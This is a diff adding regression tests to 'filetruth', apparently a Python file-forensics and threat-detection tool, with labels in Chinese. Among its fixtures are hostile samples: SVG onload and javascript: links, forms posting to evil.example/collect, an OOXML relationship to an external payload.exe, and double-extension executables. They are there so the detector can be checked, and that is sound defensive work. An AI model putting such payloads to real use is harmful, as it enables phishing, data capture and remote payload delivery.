@@ -2550,6 +2550,127 @@ def main():
         check("PE 节区" not in titles(_rep_partial) or "数据被截断" not in titles(_rep_partial),
               "PE：文件大小大于已读取字节时不误报节区数据被截断", titles(_rep_partial))
 
+    print("== 0.4.3 修复回归 ==")
+    # MP3 裸流：CRC / MPEG-2.5 / Layer II 首帧均应识别并继续 MP3 分析
+    for _hdr, _fname, _expect in (
+        (b"\xff\xfa\x90\x00", "raw_crc_mpeg1_l3.mp3", "MPEG-1 Layer III"),
+        (b"\xff\xe3\x40\x00", "raw_mpeg25_l3.mp3", "MPEG-2.5 Layer III"),
+        (b"\xff\xfd\xa0\x00", "raw_mpeg1_l2.mp3", "MPEG-1 Layer II"),
+    ):
+        _hinfo = _vcheck._parse_mpeg_header(_hdr + b"\x00" * 1024, 0)
+        _flen = _hinfo["frame_len"] if _hinfo else 0
+        _raw_mp3 = (_hdr + b"\x00" * max(0, _flen - 4)) * 3
+        _p_raw = wrb(os.path.join(dreg, _fname), _raw_mp3)
+        _rep_raw = analyze_file(_p_raw)
+        check(_rep_raw.kind == "mp3" and _rep_raw.verdict == "clean"
+              and any(k == "音频参数" and _expect in v for k, v in _rep_raw.facts),
+              f"MP3 裸流：{_expect} 首帧正确识别并解析", f"{_rep_raw.kind} {_rep_raw.verdict} {_rep_raw.facts}")
+
+    # HTML/SVG：xlink:href javascript: 与 iframe srcdoc 内的外发表单
+    _p_xlink = wrb(os.path.join(dreg, "svg_xlink.html"),
+                   b'<!doctype html><html><body><svg><a xlink:href="javascript:alert(1)">click</a></svg></body></html>')
+    _rep_xlink = analyze_file(_p_xlink)
+    check(_rep_xlink.kind == "html" and _rep_xlink.verdict == "danger" and "高风险表单提交" in titles(_rep_xlink),
+          "HTML/SVG：xlink:href javascript 伪协议判危险", f"{_rep_xlink.kind} {_rep_xlink.verdict} {titles(_rep_xlink)}")
+    _p_srcdoc = wrb(os.path.join(dreg, "srcdoc_form.html"),
+                    b'<!doctype html><html><body><iframe srcdoc="&lt;form action=&quot;https://evil.example/collect&quot;&gt;&lt;input name=p&gt;&lt;/form&gt;"></iframe></body></html>')
+    _rep_srcdoc = analyze_file(_p_srcdoc)
+    check(_rep_srcdoc.kind == "html" and _rep_srcdoc.verdict == "danger" and "高风险表单提交" in titles(_rep_srcdoc),
+          "HTML：iframe srcdoc 内外部表单判危险", f"{_rep_srcdoc.kind} {_rep_srcdoc.verdict} {titles(_rep_srcdoc)}")
+
+    # SVG / XML 声明开头的 HTML / 纯文本中以高风险标签开头
+    _p_svg = wrb(os.path.join(dreg, "evil.svg"),
+                 b'<?xml version="1.0" encoding="UTF-8"?>\n<svg xmlns="http://www.w3.org/2000/svg" '
+                 b'onload="alert(1)"><a xlink:href="javascript:alert(2)">x</a></svg>')
+    _rep_svg = analyze_file(_p_svg)
+    check(_rep_svg.kind == "html" and _rep_svg.verdict == "danger" and "高风险表单提交" in titles(_rep_svg),
+          "SVG：带 XML 声明的 .svg 内联事件/xlink 伪协议按 HTML 检测判危险", f"{_rep_svg.kind} {_rep_svg.verdict} {titles(_rep_svg)}")
+    _p_xhtml_pdf = wrb(os.path.join(dreg, "xhtml_form.pdf"),
+                       b'<?xml version="1.0"?><!DOCTYPE html><html><body><form action="https://evil.example/x"></form></body></html>')
+    _rep_xhtml_pdf = analyze_file(_p_xhtml_pdf)
+    check(_rep_xhtml_pdf.kind == "html" and _rep_xhtml_pdf.verdict == "danger",
+          "内容嗅探：带 XML 声明的 XHTML 伪装 .pdf 仍识别为 HTML 并判危险", f"{_rep_xhtml_pdf.kind} {_rep_xhtml_pdf.verdict} {titles(_rep_xhtml_pdf)}")
+    _p_txt_form = wrb(os.path.join(dreg, "renamed_form.txt"), b'<form action="https://evil.example/x"><input name=p></form>')
+    _rep_txt_form = analyze_file(_p_txt_form)
+    check(_rep_txt_form.kind == "html" and _rep_txt_form.verdict == "danger",
+          "内容嗅探：以 <form> 外发表单开头的 .txt 仍按 HTML 检测", f"{_rep_txt_form.kind} {_rep_txt_form.verdict} {titles(_rep_txt_form)}")
+
+    # ZIP 加密条目提示只列真正加密的文件名
+    _bio_enc = _io.BytesIO()
+    with _zf_mod.ZipFile(_bio_enc, "w", _zf_mod.ZIP_STORED) as _zenc:
+        _zenc.writestr("plain.txt", b"plain")
+        _zenc.writestr("secret.txt", b"secret")
+    _enc_data = bytearray(_bio_enc.getvalue())
+    _scan_pos = 0
+    while True:
+        _cp = _enc_data.find(b"PK\x01\x02", _scan_pos)
+        if _cp < 0:
+            break
+        _nlen = _struct.unpack_from("<H", _enc_data, _cp + 28)[0]
+        _ename = bytes(_enc_data[_cp + 46:_cp + 46 + _nlen]).decode("utf-8", "replace")
+        if _ename == "secret.txt":
+            _efl = _struct.unpack_from("<H", _enc_data, _cp + 8)[0] | 1
+            _struct.pack_into("<H", _enc_data, _cp + 8, _efl)
+            break
+        _scan_pos = _cp + 4
+    _p_enc_names = wrb(os.path.join(dreg, "encrypted_named.zip"), bytes(_enc_data))
+    _rep_enc_names = analyze_file(_p_enc_names)
+    _enc_finding = next((f for f in _rep_enc_names.findings if "secret.txt" in f.detail), None)
+    check(_enc_finding is not None and "plain.txt" not in _enc_finding.detail,
+          "ZIP：加密条目提示只列出实际加密的文件名", f"{[(f.title, f.detail) for f in _rep_enc_names.findings]}")
+
+    # QuickTime MOV：moov/udta 直接子原子元数据
+    _qt_text = lambda t: _struct.pack(">HH", len(t), 0x55C4) + t
+    _qt_udta = _box(b"udta", _box(b"\xa9ART", _qt_text(b"MyArtist"))
+                    + _box(b"\xa9nam", _qt_text(b"MyTitle"))
+                    + _box(b"\xa9day", _qt_text(b"2024-01-02T03:04:05Z"))
+                    + _box(b"\xa9swr", _qt_text(b"Lavf63")))
+    _qt_mov = _box(b"ftyp", b"qt  " + _struct.pack(">I", 0) + b"qt  ") + _box(b"moov", _qt_udta) + _box(b"mdat", b"")
+    _p_qt = wrb(os.path.join(dreg, "quicktime_udta.mov"), _qt_mov)
+    _rep_qt = analyze_file(_p_qt)
+    _qt_facts = dict(_rep_qt.facts)
+    check(_rep_qt.kind == "mp4" and _qt_facts.get("艺术家") == "MyArtist"
+          and _qt_facts.get("标题") == "MyTitle" and "Lavf63" in _qt_facts.get("编码软件标签 (©swr)", "")
+          and any("©day" in (ev.get("label") or "") for ev in (_rep_qt.timeline or {}).get("events", [])),
+          "MOV：moov/udta 直接子原子元数据与时间线 ©day 可解析", f"{_rep_qt.kind} {_qt_facts} {(_rep_qt.timeline or {}).get('events')}")
+    _qt_direct_ilst = _box(b"udta", _box(b"ilst", _box(b"\xa9nam", _box(b"data", _struct.pack(">II", 1, 0) + b"DirectIlstTitle"))))
+    _qt_mov2 = _box(b"ftyp", b"qt  " + _struct.pack(">I", 0) + b"qt  ") + _box(b"moov", _qt_direct_ilst) + _box(b"mdat", b"")
+    _rep_qt2 = analyze_file(wrb(os.path.join(dreg, "quicktime_direct_ilst.mov"), _qt_mov2))
+    check(_rep_qt2.kind == "mp4" and dict(_rep_qt2.facts).get("标题") == "DirectIlstTitle",
+          "MOV：moov/udta/ilst 直接子项元数据可解析", f"{_rep_qt2.kind} {dict(_rep_qt2.facts)}")
+
+    # OOXML：单引号 TargetMode / 含 hyperlink 的 rels 文件名外部关系仍检出
+    def _mk_rels_docx(_name, _rels_name, _rels_body):
+        _path = os.path.join(dreg, _name)
+        with _zf_mod.ZipFile(_path, "w", _zf_mod.ZIP_DEFLATED) as _z:
+            _z.writestr("[Content_Types].xml", '<?xml version="1.0"?><Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types"/>')
+            _z.writestr("word/document.xml", '<?xml version="1.0"?><w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main"><w:body/></w:document>')
+            _z.writestr(_rels_name, _rels_body)
+        return _path
+    _rel_xml_sq = ('<?xml version="1.0"?><Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">'
+                   '<Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/oleObject" '
+                   'Target="file://///evil.example/payload.exe" TargetMode=\'External\'/></Relationships>')
+    _p_docx_sq = _mk_rels_docx("rel_single_quote.docx", "word/_rels/document.xml.rels", _rel_xml_sq)
+    _rep_docx_sq = analyze_file(_p_docx_sq)
+    _rel_xml_hy = _rel_xml_sq.replace("TargetMode='External'", 'TargetMode="External"')
+    _p_docx_hy = _mk_rels_docx("rel_hyperlink_name.docx", "word/_rels/hyperlink.xml.rels", _rel_xml_hy)
+    _rep_docx_hy = analyze_file(_p_docx_hy)
+    check(any("外部链接" in f.title and "payload.exe" in f.detail for f in _rep_docx_sq.findings)
+          and any("外部链接" in f.title and "payload.exe" in f.detail for f in _rep_docx_hy.findings),
+          "OOXML：单引号 TargetMode 与含 hyperlink 文件名的 rels 外部关系均可检出",
+          f"sq={titles(_rep_docx_sq)} hy={titles(_rep_docx_hy)}")
+
+    # EXIF 仅有 DateTime 时“修改时间”事实不重复
+    _exif_path = os.path.join(dreg, "exif_dt_only.jpg")
+    from PIL import Image as _PILImage
+    _exif_im = _PILImage.new("RGB", (32, 32), (100, 110, 120))
+    _exif_obj = _PILImage.Exif()
+    _exif_obj[306] = "2020:01:02 03:04:05"
+    _exif_im.save(_exif_path, "JPEG", exif=_exif_obj.tobytes(), quality=85)
+    _rep_exif_dt = analyze_file(_exif_path)
+    check(sum(1 for k, _ in _rep_exif_dt.facts if k == "修改时间") == 1,
+          "EXIF：仅 DateTime 时修改时间事实不重复", str(_rep_exif_dt.facts))
+
     print("== 右键菜单开关（不触碰注册表）==")
     from filetruth import shellmenu
     if sys.platform == "win32":
@@ -2705,6 +2826,47 @@ def main():
             _err_detail = app.detail.get("1.0", "end")
         check("分析失败" in _err_detail and "正在分析" not in _err_detail,
               "GUI 分析失败后详情显示错误而非一直等待", _err_detail[:160])
+        # GUI 回归：选中“分析中”的行，后台完成后详情应自动刷新
+        import threading as _threading_mod
+        _orig_gui_analyze = gui.analyze_file
+        _gui_gate = _threading_mod.Event()
+        _gui_entered = _threading_mod.Event()
+        _p_gui_pending = os.path.join(tmpdir, "gui_pending_slow.txt")
+        with open(_p_gui_pending, "w", encoding="utf-8") as _f:
+            _f.write("gui pending regression")
+        def _slow_gui_analyze(_path, *a, **k):
+            if _path == _p_gui_pending:
+                _gui_entered.set()
+                _gui_gate.wait(5)
+            return _orig_gui_analyze(_path, *a, **k)
+        try:
+            gui.analyze_file = _slow_gui_analyze
+            app.add_file(_p_gui_pending)
+            _dlg = time.time() + 5
+            while time.time() < _dlg and not _gui_entered.is_set():
+                root.update()
+                time.sleep(0.02)
+            _iid_pending = app.path_to_iid.get(_p_gui_pending)
+            _pending_before = ""
+            if _iid_pending:
+                app.tree.selection_set(_iid_pending)
+                app._on_select(None)
+                root.update()
+                _pending_before = app.detail.get("1.0", "end")
+            _gui_gate.set()
+            _dlg = time.time() + 10
+            while time.time() < _dlg and _p_gui_pending not in app.reports:
+                root.update()
+                time.sleep(0.05)
+            root.update()
+            _pending_after = app.detail.get("1.0", "end")
+            check(bool(_iid_pending) and "正在分析" in _pending_before
+                  and _p_gui_pending in app.reports and "正在分析" not in _pending_after,
+                  "GUI 选中分析中的行，完成后详情自动刷新",
+                  f"before={_pending_before[:80]!r} after={_pending_after[:80]!r}")
+        finally:
+            _gui_gate.set()
+            gui.analyze_file = _orig_gui_analyze
         # GUI 回归：单文件校验清单 / 证据包与报告输出保护 / 线索图保存换名
         _orig_msg = {k: getattr(gui.messagebox, k) for k in ("showinfo", "showerror", "askyesnocancel")}
         _orig_fd = {k: getattr(gui.filedialog, k) for k in ("askdirectory", "askopenfilename", "asksaveasfilename")}
@@ -2760,6 +2922,75 @@ def main():
             os.remove(heat_path)
     except Exception:
         pass
+
+    print()
+    print("== 0.4.3 补充回归：BigTIFF 与双扩展名 ==\n")
+    from filetruth.magic import detect_kind
+    _extra_dir = os.path.join(SAMPLES, "_tmp_bigtiff")
+    shutil.rmtree(_extra_dir, ignore_errors=True)
+    os.makedirs(_extra_dir, exist_ok=True)
+    for _tag in (b"II+\x00", b"MM\x00+"):
+        check(detect_kind("x.bin", _tag + b"\x00" * 24) == "tiff", f"BigTIFF 魔数 { _tag!r } 识别为 TIFF", "")
+    _bt = os.path.join(_extra_dir, "sample_bigtiff.tif")
+    with open(_bt, "wb") as f:
+        f.write(b"II+\x00" + b"\x00" * 24)
+    try:
+        _brep = analyze_file(_bt)
+        check(_brep.kind == "tiff", "BigTIFF 文件按 TIFF 类型分析", _brep.kind)
+    except Exception as e:
+        check(False, "BigTIFF 文件按 TIFF 类型分析", f"{type(e).__name__}: {e}")
+    _exe_src = os.path.join(SAMPLES, "signed.exe") if has_win_exe else os.path.join(SAMPLES, "mini.exe")
+    for _fn in ("invoice.tif.exe", "invoice.svg.exe", "invoice.html.exe", "report.md.exe", "script.js.exe"):
+        _fp = os.path.join(_extra_dir, _fn)
+        shutil.copyfile(_exe_src, _fp)
+        try:
+            _er = analyze_file(_fp)
+            check("双扩展名" in titles(_er), f"双扩展名伪装 {_fn} 被识别", titles(_er))
+        except Exception as e:
+            check(False, f"双扩展名伪装 {_fn} 被识别", f"{type(e).__name__}: {e}")
+    try:
+        from filetruth.magic import EXT_MAP
+        check(EXT_MAP.get(".docm") == {"docx", "zip"} and EXT_MAP.get(".xlsm") == {"xlsx", "zip"} and EXT_MAP.get(".pptm") == {"pptx", "zip"},
+              "EXT_MAP 覆盖 .docm/.xlsm/.pptm 三种宏文档扩展名", str({k: EXT_MAP.get(k) for k in (".docm", ".xlsm", ".pptm")}))
+    except Exception as e:
+        check(False, "EXT_MAP 覆盖 .docm/.xlsm/.pptm 三种宏文档扩展名", f"{type(e).__name__}: {e}")
+    try:
+        from filetruth import batch as _fb
+        _md = os.path.join(_extra_dir, "manifest_in_dir")
+        os.makedirs(_md, exist_ok=True)
+        _keep = os.path.join(_md, "keep.txt")
+        with open(_keep, "wb") as f:
+            f.write(b"KEEP-ME\n")
+        _blocked = False
+        try:
+            _fb.make_manifest(_md, _keep, "sha256sum")
+        except ValueError:
+            _blocked = True
+        _same = open(_keep, "rb").read() == b"KEEP-ME\n"
+        check(_blocked and _same, "--make-manifest 拒绝覆盖输入目录内的普通已有文件", f"blocked={_blocked} same={_same}")
+        _own = os.path.join(_md, "SHA256SUMS.txt")
+        _i1 = _fb.make_manifest(_md, _own, "sha256sum")
+        _i2 = _fb.make_manifest(_md, _own, "sha256sum")
+        check(_i1["count"] == 1 and _i2["count"] == 1, "--make-manifest 仍允许覆盖自己生成的旧清单", f"{_i1['count']} -> {_i2['count']}")
+    except Exception as e:
+        check(False, "--make-manifest 输出保护补充用例", f"{type(e).__name__}: {e}")
+    try:
+        import time as _time
+        _clean_pdf = os.path.join(SAMPLES, "clean.pdf")
+        _big_pdf = os.path.join(_extra_dir, "big_tail.pdf")
+        with open(_clean_pdf, "rb") as _f:
+            _cdata = _f.read()
+        with open(_big_pdf, "wb") as _f:
+            _f.write(_cdata + b"\x00" * (20 * 1024 * 1024))
+        _t0 = _time.perf_counter()
+        _bigrep = analyze_file(_big_pdf)
+        _bigdt = _time.perf_counter() - _t0
+        _btitles = titles(_bigrep)
+        check(_bigrep.kind == "pdf" and "抽样扫描首尾部分" in _btitles and "结尾标记之后" in _btitles and _bigdt < 15,
+              "超大 PDF 仅抽样扫描首尾部分且保留尾部追加告警", f"{_bigdt:.2f}s {_btitles}")
+    except Exception as e:
+        check(False, "超大 PDF 仅抽样扫描首尾部分且保留尾部追加告警", f"{type(e).__name__}: {e}")
+    shutil.rmtree(_extra_dir, ignore_errors=True)
 
     print()
     print(f"结果: {passed} passed, {failed} failed")
